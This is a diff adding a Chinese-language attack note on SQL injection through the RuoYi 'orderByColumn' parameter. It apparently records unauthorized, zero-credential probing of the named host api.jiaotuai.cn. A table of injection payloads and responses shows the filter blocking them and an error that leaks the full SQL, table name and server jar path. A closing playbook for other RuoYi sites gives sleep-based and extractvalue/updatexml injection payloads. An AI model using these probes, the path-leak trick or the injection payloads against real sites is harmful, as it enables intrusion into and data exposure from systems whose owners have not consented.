@@ -1,0 +1,22 @@
+# 阴性结论：orderByColumn 不可注入
+
+## 判据矩阵（api.jiaotuai.cn，零凭据）
+| 请求 | 结果 |
+|---|---|
+| `orderByColumn=id&isAsc=asc` | 200，首行 id=1（asc 生效） |
+| `orderByColumn=(select 1)&isAsc=asc` | 500 `{"code":"500","msg":"参数不符合规范，不能进行查询"}` |
+| `orderByColumn=(case when 1=1 then id else userId end)&isAsc=asc` | 500 同上（`=` 与括号被拒） |
+| `orderByColumn=(select 1 from no_such_tbl)`（无 isAsc） | 200 正常 rows，无报错 → 表达式根本没进 SQL |
+| `orderByColumn=zzz_no_such_col&isAsc=asc` | 200，body 回显 `### SQL: select ... from user_billing_records ... order by zzz_no_such_col asc LIMIT ?` + `[/www/wwwroot/jiaotu/ruoyi.jar!/BOOT-INF/classes!/mapper/jiaotu/UserBillingRecordsMapper.xml]` |
+
+## 根因
+`SqlUtil.escapeOrderBySql()`：`SQL_PATTERN = "[a-zA-Z0-9_\\ \\,\\.]+"`，`matches()` 全串匹配；不通过即 `ServiceException("参数不符合规范，不能进行查询")`。可用字符集没有 `( ) = ' " * - /`，而 MySQL ORDER BY 想取值必须走函数/子查询 → 无法构造取值表达式。
+
+## 还能拿来干什么
+1. 传任意不存在列名（如 `zzz_no_such_col`）拿完整 SELECT 列清单、表名、jar 内 mapper 路径 —— 部署绝对路径情报。
+2. 该端点 COUNT(*) 3200 万行，单次 34–48s，布尔/时间盲注成本也不可接受。
+
+## 复用提示
+换 RuoYi 站点先打 `orderByColumn=zzz_no_such_col&isAsc=asc`：
+- 回 SQL → 该版本没开 SqlUtil 校验，改打 `orderByColumn=(select sleep(3))&isAsc=asc` 与 `extractvalue/updatexml` 报错注入（若过滤在,则转上表结论）。
+- 回「参数不符合规范」→ 本条目直接套用，别再耗时。
